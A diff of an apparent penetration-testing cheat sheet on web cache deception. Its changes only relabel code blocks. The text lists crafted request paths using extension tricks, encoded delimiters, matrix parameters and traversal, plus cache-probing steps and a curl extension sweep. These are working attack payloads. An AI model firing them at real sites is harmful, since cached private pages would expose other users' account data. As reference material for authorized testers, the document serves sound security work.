@@ -40,37 +40,37 @@ Web cache deception occurs when a cache treats a URL as public static content wh
 <summary>Static-Extension Abuse</summary>
 
 {% code title="Origin maps the path loosely; cache keys on extension" overflow="wrap" %}
-```text
+```http
 GET /my-account/foo.css HTTP/1.1
 ```
 {% endcode %}
 
 {% code title="API returns identical body for any path suffix" overflow="wrap" %}
-```text
+```http
 GET /api/users/self/profile.js HTTP/1.1
 ```
 {% endcode %}
 
 {% code title="Image/font extensions = widest default cache match" overflow="wrap" %}
-```text
+```http
 GET /account/settings.jpg HTTP/1.1
 ```
 {% endcode %}
 
 {% code title="Cache reads last extension, origin reads first" overflow="wrap" %}
-```text
+```http
 GET /account/avatar.css.jpg HTTP/1.1
 ```
 {% endcode %}
 
 {% code title="Router strips dot-file, cache keeps extension" overflow="wrap" %}
-```text
+```http
 GET /account/.css HTTP/1.1
 ```
 {% endcode %}
 
 {% code title="Cache trusts the static prefix, not the final route" overflow="wrap" %}
-```text
+```http
 GET /robots.txt/../my-account HTTP/1.1
 ```
 {% endcode %}
@@ -82,43 +82,43 @@ GET /robots.txt/../my-account HTTP/1.1
 <summary>Path-Parameter &amp; Delimiter Confusion</summary>
 
 {% code title="Spring/Tomcat/.NET strip matrix params; cache does not" overflow="wrap" %}
-```text
+```http
 GET /my-account;foo.css HTTP/1.1
 ```
 {% endcode %}
 
 {% code title="Encoded delimiter decodes at one layer only" overflow="wrap" %}
-```text
+```http
 GET /my-account%3Bfoo.css HTTP/1.1
 ```
 {% endcode %}
 
 {% code title="Origin decodes #, truncates; cache keeps literal" overflow="wrap" %}
-```text
+```http
 GET /my-account%23foo.css HTTP/1.1
 ```
 {% endcode %}
 
 {% code title="Origin treats %3F as query start" overflow="wrap" %}
-```text
+```http
 GET /my-account%3Ffoo.css HTTP/1.1
 ```
 {% endcode %}
 
 {% code title="Slash-decoding mismatch between cache and origin" overflow="wrap" %}
-```text
+```http
 GET /my-account%2ffoo.css HTTP/1.1
 ```
 {% endcode %}
 
 {% code title="Control-character truncation discrepancy" overflow="wrap" %}
-```text
+```http
 GET /my-account%00.css HTTP/1.1 / /my-account%0a.css
 ```
 {% endcode %}
 
 {% code title="Cache collapses traversal into a static dir" overflow="wrap" %}
-```text
+```http
 GET /my-account/%2e%2e/static/foo.css HTTP/1.1
 ```
 {% endcode %}
@@ -130,13 +130,13 @@ GET /my-account/%2e%2e/static/foo.css HTTP/1.1
 <summary>Discovery &amp; Cache-Rule Probing</summary>
 
 {% code title="Authorized-testing safety: isolate your own key" overflow="wrap" %}
-```text
+```http
 GET /my-account/cb-uniq1234.css HTTP/1.1
 ```
 {% endcode %}
 
 {% code title="Confirm caching: send the same request twice" overflow="wrap" %}
-```text
+```http
 X-Cache: HIT  |  CF-Cache-Status: HIT  |  Age: 42
 ```
 {% endcode %}
@@ -148,20 +148,20 @@ Cache-Control: no-store / Pragma: no-cache
 {% endcode %}
 
 {% code title="Authenticated store, unauthenticated read = confirmed" overflow="wrap" %}
-```text
+```http
 GET /my-account/foo.css HTTP/1.1
 Cookie: session=VICTIM
 ```
 {% endcode %}
 
 {% code title="Reverse-engineer the rule set from real assets" overflow="wrap" %}
-```text
+```http
 GET /static/legit.css HTTP/1.1  →  inspect Cache-Control / s-maxage
 ```
 {% endcode %}
 
 {% code title="Extension sweep — find the one rule that matches" overflow="wrap" %}
-```text
+```bash
 for e in css js png ico svg woff2 json txt pdf; do curl -s -o /dev/null -w "%{http_code} $e\n" "https://target/my-account/x.$e"; done
 ```
 {% endcode %}
@@ -227,13 +227,13 @@ Akamai: caches by path/extension via rules; ;matrix and %2f handling differ from
 {% endcode %}
 
 {% code title="Java matrix-param stripping is a built-in vector" overflow="wrap" %}
-```text
+```http
 Origin: Spring/Tomcat strip ;jsessionid and matrix params → /my-account;foo.css = /my-account.
 ```
 {% endcode %}
 
 {% code title="Loose trailing-segment routing at origin" overflow="wrap" %}
-```text
+```http
 Origin: many frameworks ignore trailing path segments → /my-account/foo.css = /my-account.
 ```
 {% endcode %}
